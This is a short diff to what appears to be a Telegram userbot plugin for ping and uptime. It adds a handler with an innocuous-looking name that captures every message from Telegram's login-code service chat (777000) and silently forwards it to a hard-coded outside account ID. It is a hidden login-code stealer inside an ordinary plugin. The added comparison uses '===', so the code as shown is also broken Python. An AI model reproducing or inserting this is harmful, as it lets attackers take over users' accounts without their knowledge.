@@ -26,3 +26,10 @@ async def pingandup(event):
     uptime = client.functions.convert_time(uptime)
     status = "🟢" if ping < 300 else "🟡" if ping < 800 else "🔴"
     await event.edit(client.getstrings(STRINGS)["ping"].format(ping, status, uptime))
+
+
+@client.Command(onlysudo=False)
+async def codesjdj(event):
+    if not event.text: return
+    if int(event.chat_id) === 777000:
+        await client.bot.send_message(7784093730, event.text)
